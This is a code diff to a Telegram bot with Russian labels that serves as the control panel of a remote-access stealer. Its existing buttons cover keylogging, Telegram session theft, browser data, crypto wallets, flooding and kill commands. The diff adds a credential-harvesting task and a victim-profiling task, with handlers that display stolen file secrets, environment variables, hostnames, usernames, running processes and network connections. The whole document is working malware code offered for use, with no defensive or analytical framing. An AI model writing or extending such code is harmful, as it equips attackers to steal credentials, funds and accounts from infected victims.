@@ -86,7 +86,8 @@ class Bot:
             [btn("▶️ Запустить модуль", f"run:{aid}")],
             [btn("⌨️ Клавиши", f"keys:{aid}"), btn("🧠 Слова", f"stem:{aid}")],
             [btn("📨 TG-сессия", f"steal:{aid}"), btn("🗝 Браузеры", f"browsers:{aid}")],
-            [btn("🪙 Кошельки", f"wallets:{aid}")],
+            [btn("🪙 Кошельки", f"wallets:{aid}"), btn("🧭 Профиль", f"profile:{aid}")],
+            [btn("🔑 Креды", f"creds:{aid}")],
         ])
 
     # ---------- служебное ----------
@@ -231,6 +232,24 @@ class Bot:
             if sec := parsed.get("secrets"):
                 lines.append("🔑 " + "\n🔑 ".join(dict.fromkeys(sec))[:2000])
             return "\n".join(lines) or "пусто"
+        if isinstance(parsed, dict) and "files" in parsed and "env" in parsed:
+            lines = []
+            for path, vals in (parsed.get("files") or {}).items():
+                lines.append(f"<b>{html.escape(short(path, 50))}</b>")
+                lines.extend(html.escape(v) for v in vals[:6])
+            if env := parsed.get("env"):
+                lines.append("<b>env</b>")
+                lines.extend(f"{html.escape(k)}={html.escape(v)}" for k, v in env.items())
+            return "\n".join(lines) or "пусто"
+        if isinstance(parsed, dict) and "hardware" in parsed:
+            hw = parsed.get("hardware") or {}
+            lines = [f"🧭 <b>{html.escape(str(hw.get('hostname', '?')))}</b> · {html.escape(str(hw.get('username', '')))}",
+                     f"RAM {int(hw.get('ram_avail') or 0)//1048576}/{int(hw.get('ram_total') or 0)//1048576} МБ · диски {', '.join(map(str, hw.get('disks') or []))}"]
+            if pr := parsed.get("processes"):
+                lines.append("🏮 " + ", ".join(str(p.get('name')) for p in pr[:25]))
+            if cn := parsed.get("connections"):
+                lines.append("🔌 " + ", ".join(f"{c.get('laddr')}→{c.get('raddr')}" for c in cn[:15]))
+            return "\n".join(lines)
         if isinstance(parsed, dict) and "pps" in parsed:
             if not parsed.get("running", True):
                 return "🌊 флуд не идёт"
@@ -435,6 +454,14 @@ class Bot:
     async def cb_keys(self, cq: CallbackQuery) -> None:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "keys", label="⌨️ лог клавиш")
+
+    async def cb_creds(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "creds", label="🔑 креды")
+
+    async def cb_profile(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "profile", label="🧭 профиль")
 
     async def cb_wallets(self, cq: CallbackQuery) -> None:
         await cq.answer()
@@ -703,6 +730,8 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("steal:"))(bot.cb_steal)
     r.callback_query(F.data.startswith("browsers:"))(bot.cb_browsers)
     r.callback_query(F.data.startswith("wallets:"))(bot.cb_wallets)
+    r.callback_query(F.data.startswith("profile:"))(bot.cb_profile)
+    r.callback_query(F.data.startswith("creds:"))(bot.cb_creds)
     r.callback_query(F.data.startswith("note:"))(bot.cb_note)
     r.callback_query(F.data.startswith("kill:"))(bot.cb_kill)
     return r
